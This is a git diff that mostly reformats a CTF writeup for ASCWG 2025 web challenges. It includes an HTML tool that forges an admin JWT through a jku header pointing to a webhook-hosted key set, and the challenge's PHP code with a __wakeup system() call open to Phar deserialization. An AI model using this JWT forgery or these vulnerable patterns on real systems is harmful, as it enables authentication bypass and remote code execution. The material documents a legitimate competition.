@@ -1,5 +1,6 @@
 ---
 title:  "Arab Security Conference War Games (ASCWG) 2025 Quals CTF Writeup"
+short_title: "ASCWG 2025 Quals"
 description: Web challenge from ASCWG CTF.
 image: 
   path: /assets/img/blog/attachments_ASCWG/ascwg_2025.jpg
@@ -7,7 +8,7 @@ date:   2025-08-06 04:17:11 +0300
 kind: ctf
 categories: [Web]
 tags: [JWT, Insecure Deserialization, Race Condition, SQL Injection]
-case:
+details:
   event: ASCWG 2025 Qualifiers
   team: 4ay 5amseena
   rank: 4
@@ -79,573 +80,289 @@ Check out this beast of an HTML file Claude generated (first time I've seen an e
 Exploit.html :
 ```html
 <!DOCTYPE html>
-
 <html lang="en">
-
 <head>
-
-    <meta charset="UTF-8">
-
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-
-    <title>JWKS Generator & JWT Signer</title>
-
-    <style>
-
-        body {
-
-            font-family: 'Courier New', monospace;
-
-            background: linear-gradient(135deg, #667eea, #764ba2);
-
-            color: #fff;
-
-            margin: 0;
-
-            padding: 20px;
-
-            min-height: 100vh;
-
-        }
-
-        .container {
-
-            max-width: 1200px;
-
-            margin: 0 auto;
-
-            background: rgba(0, 0, 0, 0.8);
-
-            border-radius: 15px;
-
-            padding: 30px;
-
-            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.5);
-
-        }
-
-        h1 {
-
-            text-align: center;
-
-            color: #4ecdc4;
-
-            text-shadow: 0 0 20px rgba(78, 205, 196, 0.5);
-
-            margin-bottom: 30px;
-
-        }
-
-        .section {
-
-            margin: 20px 0;
-
-            padding: 20px;
-
-            background: rgba(255, 255, 255, 0.1);
-
-            border-radius: 10px;
-
-            border-left: 4px solid #4ecdc4;
-
-        }
-
-        button {
-
-            background: linear-gradient(45deg, #4ecdc4, #44a08d);
-
-            color: #000;
-
-            border: none;
-
-            padding: 12px 25px;
-
-            border-radius: 8px;
-
-            cursor: pointer;
-
-            font-weight: bold;
-
-            margin: 10px 5px;
-
-            transition: all 0.3s;
-
-        }
-
-        button:hover {
-
-            transform: translateY(-2px);
-
-            box-shadow: 0 8px 20px rgba(78, 205, 196, 0.4);
-
-        }
-
-        .output {
-
-            background: rgba(0, 0, 0, 0.6);
-
-            padding: 15px;
-
-            border-radius: 8px;
-
-            word-break: break-all;
-
-            margin-top: 10px;
-
-            border: 1px solid #333;
-
-            font-family: monospace;
-
-            font-size: 12px;
-
-            max-height: 300px;
-
-            overflow-y: auto;
-
-        }
-
-        .success { color: #4ecdc4; }
-
-        .warning { color: #ffa726; }
-
-        .error { color: #ef5350; }
-
-        textarea {
-
-            width: 100%;
-
-            height: 150px;
-
-            background: rgba(0, 0, 0, 0.5);
-
-            border: 1px solid #4ecdc4;
-
-            border-radius: 5px;
-
-            color: #fff;
-
-            font-family: 'Courier New', monospace;
-
-            padding: 10px;
-
-            box-sizing: border-box;
-
-            resize: vertical;
-
-        }
-
-        input {
-
-            width: 100%;
-
-            padding: 10px;
-
-            background: rgba(0, 0, 0, 0.5);
-
-            border: 1px solid #4ecdc4;
-
-            border-radius: 5px;
-
-            color: #fff;
-
-            font-family: 'Courier New', monospace;
-
-            box-sizing: border-box;
-
-        }
-
-    </style>
-
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>JWKS Generator & JWT Signer</title>
+    <style>
+        body {
+            font-family: 'Courier New', monospace;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            color: #fff;
+            margin: 0;
+            padding: 20px;
+            min-height: 100vh;
+        }
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 15px;
+            padding: 30px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.5);
+        }
+        h1 {
+            text-align: center;
+            color: #4ecdc4;
+            text-shadow: 0 0 20px rgba(78, 205, 196, 0.5);
+            margin-bottom: 30px;
+        }
+        .section {
+            margin: 20px 0;
+            padding: 20px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 10px;
+            border-left: 4px solid #4ecdc4;
+        }
+        button {
+            background: linear-gradient(45deg, #4ecdc4, #44a08d);
+            color: #000;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-weight: bold;
+            margin: 10px 5px;
+            transition: all 0.3s;
+        }
+        button:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 8px 20px rgba(78, 205, 196, 0.4);
+        }
+        .output {
+            background: rgba(0, 0, 0, 0.6);
+            padding: 15px;
+            border-radius: 8px;
+            word-break: break-all;
+            margin-top: 10px;
+            border: 1px solid #333;
+            font-family: monospace;
+            font-size: 12px;
+            max-height: 300px;
+            overflow-y: auto;
+        }
+        .success { color: #4ecdc4; }
+        .warning { color: #ffa726; }
+        .error { color: #ef5350; }
+        textarea {
+            width: 100%;
+            height: 150px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid #4ecdc4;
+            border-radius: 5px;
+            color: #fff;
+            font-family: 'Courier New', monospace;
+            padding: 10px;
+            box-sizing: border-box;
+            resize: vertical;
+        }
+        input {
+            width: 100%;
+            padding: 10px;
+            background: rgba(0, 0, 0, 0.5);
+            border: 1px solid #4ecdc4;
+            border-radius: 5px;
+            color: #fff;
+            font-family: 'Courier New', monospace;
+            box-sizing: border-box;
+        }
+    </style>
 </head>
-
 <body>
+    <div class="container">
+        <h1>🔐 JWKS Generator & JWT Signer</h1>
+        <div class="section">
+            <h3>Step 1: Generate RSA Key Pair</h3>
+            <button onclick="generateRSAKeyPair()">🔑 Generate RSA Keys</button>
+            <div id="keyOutput" class="output">Click "Generate RSA Keys" to create a key pair</div>
+        </div>
 
-    <div class="container">
+        <div class="section">
+            <h3>Step 2: Generate JWKS (Host this on your webhook)</h3>
+            <button onclick="generateJWKS()">📋 Generate JWKS</button>
+            <button onclick="copyJWKS()">📥 Copy JWKS</button>
+            <div id="jwksOutput" class="output">Generate RSA keys first</div>
+        </div>
 
-        <h1>🔐 JWKS Generator & JWT Signer</h1>
-
-        <div class="section">
-
-            <h3>Step 1: Generate RSA Key Pair</h3>
-
-            <button onclick="generateRSAKeyPair()">🔑 Generate RSA Keys</button>
-
-            <div id="keyOutput" class="output">Click "Generate RSA Keys" to create a key pair</div>
-
-        </div>
-
-  
-
-        <div class="section">
-
-            <h3>Step 2: Generate JWKS (Host this on your webhook)</h3>
-
-            <button onclick="generateJWKS()">📋 Generate JWKS</button>
-
-            <button onclick="copyJWKS()">📥 Copy JWKS</button>
-
-            <div id="jwksOutput" class="output">Generate RSA keys first</div>
-
-        </div>
-
-  
-
-        <div class="section">
-
-            <h3>Step 3: Create JWT with RSA Signature</h3>
-
-            <label>JWT Header:</label>
-
-            <textarea id="jwtHeader">{
-
-  "alg": "RS256",
-
-  "typ": "JWT",
-
-  "jku": "http://34.9.3.251:9001/redirect/?url=https://webhook.site/9667e68a-a68a-47a6-89e3-49b87606ffc3/jwks.json"
-
+        <div class="section">
+            <h3>Step 3: Create JWT with RSA Signature</h3>
+            <label>JWT Header:</label>
+            <textarea id="jwtHeader">{
+  "alg": "RS256",
+  "typ": "JWT",
+  "jku": "http://34.9.3.251:9001/redirect/?url=https://webhook.site/9667e68a-a68a-47a6-89e3-49b87606ffc3/jwks.json"
 }</textarea>
-
-            <label>JWT Payload:</label>
-
-            <textarea id="jwtPayload">{
-
-  "sub": "admin",
-
-  "username": "admin",
-
-  "iat": 1722535662,
-
-  "exp": 1722539262
-
+            <label>JWT Payload:</label>
+            <textarea id="jwtPayload">{
+  "sub": "admin",
+  "username": "admin",
+  "iat": 1722535662,
+  "exp": 1722539262
 }</textarea>
-
-            <button onclick="updateTimestamps()">🕒 Update Timestamps</button>
-
-            <button onclick="generateJWT()">🚀 Generate JWT</button>
-
-            <div id="jwtOutput" class="output">Generate RSA keys and then create JWT</div>
-
-        </div>
-
-  
-
-        <div class="section warning">
-
-            <h3>⚠️ Instructions</h3>
-
-            <ol>
-
-                <li><strong>Generate RSA Keys:</strong> Creates public/private key pair</li>
-
-                <li><strong>Copy JWKS:</strong> Host this JSON on your webhook endpoint</li>
-
-                <li><strong>Generate JWT:</strong> Creates properly signed JWT with RS256</li>
-
-                <li><strong>Test:</strong> Use the JWT as auth cookie in your requests</li>
-
-            </ol>
-
-        </div>
-
-    </div>
-
-  
-
-    <script>
-
-        let privateKey = null;
-
-        let publicKey = null;
-
-        let jwk = null;
-
-  
-
-        async function generateRSAKeyPair() {
-
-            try {
-
-                const keyPair = await crypto.subtle.generateKey(
-
-                    {
-
-                        name: "RSASSA-PKCS1-v1_5",
-
-                        modulusLength: 2048,
-
-                        publicExponent: new Uint8Array([1, 0, 1]),
-
-                        hash: "SHA-256"
-
-                    },
-
-                    true,
-
-                    ["sign", "verify"]
-
-                );
-
-  
-
-                privateKey = keyPair.privateKey;
-
-                publicKey = keyPair.publicKey;
-
-  
-
-                // Export public key as JWK
-
-                jwk = await crypto.subtle.exportKey("jwk", publicKey);
-
-                jwk.kid = "1";
-
-                jwk.alg = "RS256";
-
-                jwk.use = "sig";
-
-  
-
-                document.getElementById('keyOutput').innerHTML = `
-
-                    <div class="success">✅ RSA Key Pair Generated Successfully!</div>
-
-                    <div><strong>Key Length:</strong> 2048 bits</div>
-
-                    <div><strong>Algorithm:</strong> RS256 (RSA with SHA-256)</div>
-
-                    <div><strong>Key ID:</strong> 1</div>
-
-                `;
-
-            } catch (error) {
-
-                document.getElementById('keyOutput').innerHTML = `
-
-                    <div class="error">❌ Error: ${error.message}</div>
-
-                `;
-
-            }
-
-        }
-
-  
-
-        function generateJWKS() {
-
-            if (!jwk) {
-
-                alert('Generate RSA keys first!');
-
-                return;
-
-            }
-
-  
-
-            const jwks = {
-
-                keys: [jwk]
-
-            };
-
-  
-
-            document.getElementById('jwksOutput').innerHTML = `
-
-                <div class="success"><strong>JWKS JSON (Host this on your webhook):</strong></div>
-
-                <pre>${JSON.stringify(jwks, null, 2)}</pre>
-
-            `;
-
-        }
-
-  
-
-        function copyJWKS() {
-
-            if (!jwk) {
-
-                alert('Generate RSA keys first!');
-
-                return;
-
-            }
-
-  
-
-            const jwks = {
-
-                keys: [jwk]
-
-            };
-
-  
-
-            navigator.clipboard.writeText(JSON.stringify(jwks, null, 2)).then(() => {
-
-                alert('JWKS copied to clipboard! Paste this as the response body on your webhook.');
-
-            });
-
-        }
-
-  
-
-        function updateTimestamps() {
-
-            const now = Math.floor(Date.now() / 1000);
-
-            const exp = now + 3600; // 1 hour from now
-
-            const payload = JSON.parse(document.getElementById('jwtPayload').value);
-
-            payload.iat = now;
-
-            payload.exp = exp;
-
-            document.getElementById('jwtPayload').value = JSON.stringify(payload, null, 2);
-
-        }
-
-  
-
-        function base64urlEncode(arrayBuffer) {
-
-            const bytes = new Uint8Array(arrayBuffer);
-
-            let binary = '';
-
-            for (let i = 0; i < bytes.byteLength; i++) {
-
-                binary += String.fromCharCode(bytes[i]);
-
-            }
-
-            return btoa(binary)
-
-                .replace(/\+/g, '-')
-
-                .replace(/\//g, '_')
-
-                .replace(/=/g, '');
-
-        }
-
-  
-
-        function base64urlEncodeString(str) {
-
-            return btoa(str)
-
-                .replace(/\+/g, '-')
-
-                .replace(/\//g, '_')
-
-                .replace(/=/g, '');
-
-        }
-
-  
-
-        async function generateJWT() {
-
-            if (!privateKey) {
-
-                alert('Generate RSA keys first!');
-
-                return;
-
-            }
-
-  
-
-            try {
-
-                const header = JSON.parse(document.getElementById('jwtHeader').value);
-
-                const payload = JSON.parse(document.getElementById('jwtPayload').value);
-
-  
-
-                const encodedHeader = base64urlEncodeString(JSON.stringify(header));
-
-                const encodedPayload = base64urlEncodeString(JSON.stringify(payload));
-
-                const data = encodedHeader + '.' + encodedPayload;
-
-                const encoder = new TextEncoder();
-
-                const dataBuffer = encoder.encode(data);
-
-  
-
-                const signature = await crypto.subtle.sign(
-
-                    "RSASSA-PKCS1-v1_5",
-
-                    privateKey,
-
-                    dataBuffer
-
-                );
-
-  
-
-                const encodedSignature = base64urlEncode(signature);
-
-                const jwt = data + '.' + encodedSignature;
-
-  
-
-                document.getElementById('jwtOutput').innerHTML = `
-
-                    <div class="success"><strong>✅ JWT Generated Successfully!</strong></div>
-
-                    <div><strong>Algorithm:</strong> RS256</div>
-
-                    <div><strong>JWT Token:</strong></div>
-
-                    <div style="color: #4ecdc4; word-break: break-all; margin: 10px 0; padding: 10px; background: rgba(0,0,0,0.3); border-radius: 5px;">
-
-                        ${jwt}
-
-                    </div>
-
-                    <div><strong>Usage:</strong> Set this as your 'auth' cookie value</div>
-
-                `;
-
-  
-
-            } catch (error) {
-
-                document.getElementById('jwtOutput').innerHTML = `
-
-                    <div class="error">❌ Error: ${error.message}</div>
-
-                `;
-
-            }
-
-        }
-
-  
-
-        // Auto-update timestamps on page load
-
-        window.onload = function() {
-
-            updateTimestamps();
-
-        };
-
-    </script>
-
+            <button onclick="updateTimestamps()">🕒 Update Timestamps</button>
+            <button onclick="generateJWT()">🚀 Generate JWT</button>
+            <div id="jwtOutput" class="output">Generate RSA keys and then create JWT</div>
+        </div>
+
+        <div class="section warning">
+            <h3>⚠️ Instructions</h3>
+            <ol>
+                <li><strong>Generate RSA Keys:</strong> Creates public/private key pair</li>
+                <li><strong>Copy JWKS:</strong> Host this JSON on your webhook endpoint</li>
+                <li><strong>Generate JWT:</strong> Creates properly signed JWT with RS256</li>
+                <li><strong>Test:</strong> Use the JWT as auth cookie in your requests</li>
+            </ol>
+        </div>
+    </div>
+
+    <script>
+        let privateKey = null;
+        let publicKey = null;
+        let jwk = null;
+
+        async function generateRSAKeyPair() {
+            try {
+                const keyPair = await crypto.subtle.generateKey(
+                    {
+                        name: "RSASSA-PKCS1-v1_5",
+                        modulusLength: 2048,
+                        publicExponent: new Uint8Array([1, 0, 1]),
+                        hash: "SHA-256"
+                    },
+                    true,
+                    ["sign", "verify"]
+                );
+
+                privateKey = keyPair.privateKey;
+                publicKey = keyPair.publicKey;
+
+                // Export public key as JWK
+                jwk = await crypto.subtle.exportKey("jwk", publicKey);
+                jwk.kid = "1";
+                jwk.alg = "RS256";
+                jwk.use = "sig";
+
+                document.getElementById('keyOutput').innerHTML = `
+                    <div class="success">✅ RSA Key Pair Generated Successfully!</div>
+                    <div><strong>Key Length:</strong> 2048 bits</div>
+                    <div><strong>Algorithm:</strong> RS256 (RSA with SHA-256)</div>
+                    <div><strong>Key ID:</strong> 1</div>
+                `;
+            } catch (error) {
+                document.getElementById('keyOutput').innerHTML = `
+                    <div class="error">❌ Error: ${error.message}</div>
+                `;
+            }
+        }
+
+        function generateJWKS() {
+            if (!jwk) {
+                alert('Generate RSA keys first!');
+                return;
+            }
+
+            const jwks = {
+                keys: [jwk]
+            };
+
+            document.getElementById('jwksOutput').innerHTML = `
+                <div class="success"><strong>JWKS JSON (Host this on your webhook):</strong></div>
+                <pre>${JSON.stringify(jwks, null, 2)}</pre>
+            `;
+        }
+
+        function copyJWKS() {
+            if (!jwk) {
+                alert('Generate RSA keys first!');
+                return;
+            }
+
+            const jwks = {
+                keys: [jwk]
+            };
+
+            navigator.clipboard.writeText(JSON.stringify(jwks, null, 2)).then(() => {
+                alert('JWKS copied to clipboard! Paste this as the response body on your webhook.');
+            });
+        }
+
+        function updateTimestamps() {
+            const now = Math.floor(Date.now() / 1000);
+            const exp = now + 3600; // 1 hour from now
+            const payload = JSON.parse(document.getElementById('jwtPayload').value);
+            payload.iat = now;
+            payload.exp = exp;
+            document.getElementById('jwtPayload').value = JSON.stringify(payload, null, 2);
+        }
+
+        function base64urlEncode(arrayBuffer) {
+            const bytes = new Uint8Array(arrayBuffer);
+            let binary = '';
+            for (let i = 0; i < bytes.byteLength; i++) {
+                binary += String.fromCharCode(bytes[i]);
+            }
+            return btoa(binary)
+                .replace(/\+/g, '-')
+                .replace(/\//g, '_')
+                .replace(/=/g, '');
+        }
+
+        function base64urlEncodeString(str) {
+            return btoa(str)
+                .replace(/\+/g, '-')
+                .replace(/\//g, '_')
+                .replace(/=/g, '');
+        }
+
+        async function generateJWT() {
+            if (!privateKey) {
+                alert('Generate RSA keys first!');
+                return;
+            }
+
+            try {
+                const header = JSON.parse(document.getElementById('jwtHeader').value);
+                const payload = JSON.parse(document.getElementById('jwtPayload').value);
+
+                const encodedHeader = base64urlEncodeString(JSON.stringify(header));
+                const encodedPayload = base64urlEncodeString(JSON.stringify(payload));
+                const data = encodedHeader + '.' + encodedPayload;
+                const encoder = new TextEncoder();
+                const dataBuffer = encoder.encode(data);
+
+                const signature = await crypto.subtle.sign(
+                    "RSASSA-PKCS1-v1_5",
+                    privateKey,
+                    dataBuffer
+                );
+
+                const encodedSignature = base64urlEncode(signature);
+                const jwt = data + '.' + encodedSignature;
+
+                document.getElementById('jwtOutput').innerHTML = `
+                    <div class="success"><strong>✅ JWT Generated Successfully!</strong></div>
+                    <div><strong>Algorithm:</strong> RS256</div>
+                    <div><strong>JWT Token:</strong></div>
+                    <div style="color: #4ecdc4; word-break: break-all; margin: 10px 0; padding: 10px; background: rgba(0,0,0,0.3); border-radius: 5px;">
+                        ${jwt}
+                    </div>
+                    <div><strong>Usage:</strong> Set this as your 'auth' cookie value</div>
+                `;
+
+            } catch (error) {
+                document.getElementById('jwtOutput').innerHTML = `
+                    <div class="error">❌ Error: ${error.message}</div>
+                `;
+            }
+        }
+
+        // Auto-update timestamps on page load
+        window.onload = function() {
+            updateTimestamps();
+        };
+    </script>
 </body>
-
 </html>
 ```
 
@@ -667,323 +384,164 @@ it was a simple direct Phar Deserialization Attack
 relevant source code :
 ```php
 <?php
-
 error_reporting(0);
-
 ini_set('display_errors', 0);
 
-  
-
 class Logger {
-
-    public static function log($user, $action) {
-
-        $file = __DIR__ . '/logs/audit.log';
-
-        file_put_contents($file, date("[Y-m-d H:i:s] ") . "$user: $action\n", FILE_APPEND);
-
-    }
-
+    public static function log($user, $action) {
+        $file = __DIR__ . '/logs/audit.log';
+        file_put_contents($file, date("[Y-m-d H:i:s] ") . "$user: $action\n", FILE_APPEND);
+    }
 }
-
-  
 
 class Analytics {
-
-    public function generateStats($file) {
-
-        echo "<div class='info'>Analyzing report: " . htmlspecialchars($file) . "</div>";
-
-    }
-
+    public function generateStats($file) {
+        echo "<div class='info'>Analyzing report: " . htmlspecialchars($file) . "</div>";
+    }
 }
-
-  
 
 class SystemTask {
-
-    private $task;
-
-    public function __construct($task) {
-
-        $this->task = $task;
-
-    }
-
-    public function __wakeup() {
-
-        @system($this->task);
-
-    }
-
+    private $task;
+    public function __construct($task) {
+        $this->task = $task;
+    }
+    public function __wakeup() {
+        @system($this->task);
+    }
 }
-
-  
 
 if (isset($_GET['cmd'])){
-
-  $_GET['cmd'] = "";
-
-  system($_GET['cmd']);
-
+  $_GET['cmd'] = "";
+  system($_GET['cmd']);
 }
-
-  
 
 $uploadDir = __DIR__ . '/uploads/';
-
 if (!file_exists($uploadDir)) {
-
-    mkdir($uploadDir, 0777, true);
-
+    mkdir($uploadDir, 0777, true);
 }
-
-  
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST' && isset($_FILES['report_file'])) {
+    $allowedTypes = ['application/pdf', 'application/octet-stream'];
+    $filename = basename($_FILES['report_file']['name']);
+    $targetPath = $uploadDir . $filename;
+    $mime = mime_content_type($_FILES['report_file']['tmp_name']);
+    $extension = strtolower(pathinfo($filename, PATHINFO_EXTENSION));
+    $blacklistedExtensions = ['php','php4','php5','php7','php8','phtml','phps','ini','htaccess','zip','tar','7z','phar'];
 
-    $allowedTypes = ['application/pdf', 'application/octet-stream'];
-
-    $filename = basename($_FILES['report_file']['name']);
-
-    $targetPath = $uploadDir . $filename;
-
-    $mime = mime_content_type($_FILES['report_file']['tmp_name']);
-
-    $extension = strtolower(pathinfo($filename, PATHINFO_EXTENSION));
-
-    $blacklistedExtensions = ['php','php4','php5','php7','php8','phtml','phps','ini','htaccess','zip','tar','7z','phar'];
-
-  
-
-    if (preg_match('/php\d*$/i', $extension) || in_array($extension, $blacklistedExtensions)) {
-
-        echo "<div class='error'>Upload failed: file extension is not allowed.</div>";
-
-    } elseif (in_array($mime, $allowedTypes)) {
-
-        if (move_uploaded_file($_FILES['report_file']['tmp_name'], $targetPath)) {
-
-            Logger::log("visitor", "Uploaded file: " . $filename);
-
-            echo "<div class='success'>Upload successful: " . htmlspecialchars($filename) . "</div>";
-
-        } else {
-
-            echo "<div class='error'>Upload failed.</div>";
-
-        }
-
-    } else {
-
-        echo "<div class='error'>Unsupported file type.</div>";
-
-    }
-
+    if (preg_match('/php\d*$/i', $extension) || in_array($extension, $blacklistedExtensions)) {
+        echo "<div class='error'>Upload failed: file extension is not allowed.</div>";
+    } elseif (in_array($mime, $allowedTypes)) {
+        if (move_uploaded_file($_FILES['report_file']['tmp_name'], $targetPath)) {
+            Logger::log("visitor", "Uploaded file: " . $filename);
+            echo "<div class='success'>Upload successful: " . htmlspecialchars($filename) . "</div>";
+        } else {
+            echo "<div class='error'>Upload failed.</div>";
+        }
+    } else {
+        echo "<div class='error'>Unsupported file type.</div>";
+    }
 }
-
-  
 
 function previewReport($file) {
+    $safeFile = basename($file);
+    $fullPath = __DIR__ . "/uploads/" . $safeFile;
 
-    $safeFile = basename($file);
+    if (!file_exists($fullPath)) {
+        echo "<div class='error'>File not found.</div>";
+        return;
+    }
 
-    $fullPath = __DIR__ . "/uploads/" . $safeFile;
+    $extension = strtolower(pathinfo($safeFile, PATHINFO_EXTENSION));
 
-  
-
-    if (!file_exists($fullPath)) {
-
-        echo "<div class='error'>File not found.</div>";
-
-        return;
-
-    }
-
-  
-
-    $extension = strtolower(pathinfo($safeFile, PATHINFO_EXTENSION));
-
-  
-
-    if ($extension === 'pdf') {
-
-        echo "<h3>Previewing PDF:</h3>";
-
-        echo "<iframe src='uploads/" . htmlspecialchars($safeFile) . "' width='100%' height='500px'></iframe>";
-
-    } elseif ($extension !== 'pdf') {
-
-        try {
-
-            $explor = new Phar($fullPath);
-
-            $meta = $explor->getMetadata();
-
-            $analytics = new Analytics();
-
-            $analytics->generateStats($safeFile);
-
-            if (isset($meta['data'])) echo $meta['data'];
-
-            $content = @file_get_contents($fullPath);
-
-            echo "<pre>" . htmlspecialchars($content ?: "No test.txt inside archive.") . "</pre>";
-
-        } catch (Exception $e) {
-
-            echo "<div class='error'>Error reading file: " . htmlspecialchars($e->getMessage()) . "</div>";
-
-        }
-
-    } else {
-
-        echo "<div class='error'>Unsupported file format.</div>";
-
-    }
-
+    if ($extension === 'pdf') {
+        echo "<h3>Previewing PDF:</h3>";
+        echo "<iframe src='uploads/" . htmlspecialchars($safeFile) . "' width='100%' height='500px'></iframe>";
+    } elseif ($extension !== 'pdf') {
+        try {
+            $explor = new Phar($fullPath);
+            $meta = $explor->getMetadata();
+            $analytics = new Analytics();
+            $analytics->generateStats($safeFile);
+            if (isset($meta['data'])) echo $meta['data'];
+            $content = @file_get_contents($fullPath);
+            echo "<pre>" . htmlspecialchars($content ?: "No test.txt inside archive.") . "</pre>";
+        } catch (Exception $e) {
+            echo "<div class='error'>Error reading file: " . htmlspecialchars($e->getMessage()) . "</div>";
+        }
+    } else {
+        echo "<div class='error'>Unsupported file format.</div>";
+    }
 }
-
-  
 
 echo '<!DOCTYPE html><html><head><title>Report Upload Portal</title>';
-
 echo '<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap" rel="stylesheet">';
-
 echo '<style>
-
-    body {
-
-        font-family: "Inter", sans-serif;
-
-        background-color: #f1f5f9;
-
-        color: #1e293b;
-
-        padding: 40px;
-
-    }
-
-    h2, h3 {
-
-        color: #0f172a;
-
-    }
-
-    .container {
-
-        background: #ffffff;
-
-        padding: 30px;
-
-        border-radius: 10px;
-
-        box-shadow: 0 5px 15px rgba(0,0,0,0.05);
-
-        max-width: 700px;
-
-        margin: 0 auto;
-
-    }
-
-    input[type="file"], input[type="text"] {
-
-        padding: 10px;
-
-        border: 1px solid #cbd5e1;
-
-        border-radius: 6px;
-
-        width: 100%;
-
-        margin-bottom: 15px;
-
-    }
-
-    input[type="submit"] {
-
-        background-color: #2563eb;
-
-        color: white;
-
-        padding: 10px 20px;
-
-        border: none;
-
-        border-radius: 6px;
-
-        cursor: pointer;
-
-        font-weight: bold;
-
-    }
-
-    input[type="submit"]:hover {
-
-        background-color: #1d4ed8;
-
-    }
-
-    .success { background: #dcfce7; padding: 10px; color: #15803d; margin: 15px 0; border-left: 4px solid #22c55e; }
-
-    .error { background: #fee2e2; padding: 10px; color: #b91c1c; margin: 15px 0; border-left: 4px solid #ef4444; }
-
-    .info { background: #e0f2fe; padding: 10px; color: #0369a1; margin: 15px 0; border-left: 4px solid #0ea5e9; }
-
-    pre {
-
-        background: #f3f4f6;
-
-        padding: 15px;
-
-        border-radius: 8px;
-
-        overflow-x: auto;
-
-    }
-
+    body {
+        font-family: "Inter", sans-serif;
+        background-color: #f1f5f9;
+        color: #1e293b;
+        padding: 40px;
+    }
+    h2, h3 {
+        color: #0f172a;
+    }
+    .container {
+        background: #ffffff;
+        padding: 30px;
+        border-radius: 10px;
+        box-shadow: 0 5px 15px rgba(0,0,0,0.05);
+        max-width: 700px;
+        margin: 0 auto;
+    }
+    input[type="file"], input[type="text"] {
+        padding: 10px;
+        border: 1px solid #cbd5e1;
+        border-radius: 6px;
+        width: 100%;
+        margin-bottom: 15px;
+    }
+    input[type="submit"] {
+        background-color: #2563eb;
+        color: white;
+        padding: 10px 20px;
+        border: none;
+        border-radius: 6px;
+        cursor: pointer;
+        font-weight: bold;
+    }
+    input[type="submit"]:hover {
+        background-color: #1d4ed8;
+    }
+    .success { background: #dcfce7; padding: 10px; color: #15803d; margin: 15px 0; border-left: 4px solid #22c55e; }
+    .error { background: #fee2e2; padding: 10px; color: #b91c1c; margin: 15px 0; border-left: 4px solid #ef4444; }
+    .info { background: #e0f2fe; padding: 10px; color: #0369a1; margin: 15px 0; border-left: 4px solid #0ea5e9; }
+    pre {
+        background: #f3f4f6;
+        padding: 15px;
+        border-radius: 8px;
+        overflow-x: auto;
+    }
 </style>';
-
 echo '</head><body>';
-
 echo '<div class="container">';
-
 echo '<h2>📤 Upload Monthly Report (.pdf)</h2>';
-
 echo '<form method="POST" enctype="multipart/form-data">';
-
 echo '<input type="file" name="report_file" accept=".pdf" required>';
-
 echo '<input type="submit" value="Upload Report">';
-
 echo '</form>';
-
 echo '<h3>🔎 Preview a Report</h3>';
-
 echo '<form method="GET">';
-
 echo '<input type="text" name="report" placeholder="example.pdf" required>';
-
 echo '<input type="submit" value="Preview">';
-
 echo '</form>';
-
 echo '</div>';
 
-  
-
 if (isset($_GET['report'])) {
-
-    echo '<div class="container" style="margin-top:30px">';
-
-    previewReport($_GET['report']);
-
-    echo '</div>';
-
+    echo '<div class="container" style="margin-top:30px">';
+    previewReport($_GET['report']);
+    echo '</div>';
 }
-
 echo '</body></html>';
-
 ?>
 ```
 ### Code Review - The Smoking Gun
@@ -1109,7 +667,7 @@ so that's why our uploading to a file name with no dots or extensions at all did
 let's go in more details about how the function works.
 let's take the working bypass (double extension) as an example :
 
-##### **Step 1: Entry Point - `phar_detect_phar_fname_ext`**
+#### **Step 1: Entry Point - `phar_detect_phar_fname_ext`**
 For filename `x.phar.txt` (length = 10):
 ```c
 ### Step 1: Entry Point - `phar_detect_phar_fname_ext`
@@ -1124,7 +682,7 @@ For filename `x.phar.txt` (length = 10):
 
 **Cache lookup section:** The function first checks if the file is already in cache (`phar_fname_map` or `cached_phars`). For a new file `x.phar.txt`, this would likely return nothing, so we proceed to the extension detection logic.
 
-##### **Step 2: Extension Detection Logic**
+#### **Step 2: Extension Detection Logic**
 ```C
 pos = memchr(filename + 1, '.', filename_len);
 ```
@@ -1163,7 +721,7 @@ slash = memchr(pos, '/', filename_len - (pos - filename));
 - Searches for '/' from the '.' position onward
 - `slash = NULL` (no '/' found in `.phar.txt`)
 
-##### Step 3: No Directory Separator Path
+#### Step 3: No Directory Separator Path
 
 ```c
 
@@ -1185,7 +743,7 @@ if (!slash) {
 - `*ext_len = strlen(pos)` → 9 (length of `.phar.txt`)
 - Calls `phar_check_str(filename, ".phar.txt", 9, executable, for_create)` *so if the filename was x.txt.txt it will not work ! and will return the same previous error message*
 
-##### Step 4: `phar_check_str` Analysis
+#### Step 4: `phar_check_str` Analysis
 
 Now we call `phar_check_str` with:
 
